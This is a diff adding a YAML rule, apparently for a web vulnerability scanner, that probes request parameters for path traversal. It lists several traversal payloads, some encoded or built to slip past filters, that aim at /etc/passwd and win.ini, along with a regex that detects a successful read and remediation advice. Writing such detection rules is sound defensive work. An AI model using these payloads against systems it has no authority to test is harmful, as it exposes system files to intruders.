@@ -1,0 +1,22 @@
+
+id: path-traversal
+name: Path traversal / local file inclusion
+type: active
+run_for: parameter
+severity: high
+confidence: certain
+tags: [lfi]
+description: A traversal sequence in the parameter returned the contents of a system file.
+remediation: Map user input to an allow-list of files; never use it in a file path.
+payloads:
+  - "../../../../../../../../etc/passwd"
+  - "....//....//....//....//....//etc/passwd"
+  - "..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd"
+  - "/etc/passwd"
+  - "..\\..\\..\\..\\..\\..\\windows\\win.ini"
+insert: replace
+match:
+  - where: response.body
+    regex: '(root:[x*]?:0:0:|\[fonts\]|; for 16-bit app support)'
+    absent_in_baseline: true
+report: "{{payload}} in {{param}} returned {{match}}."
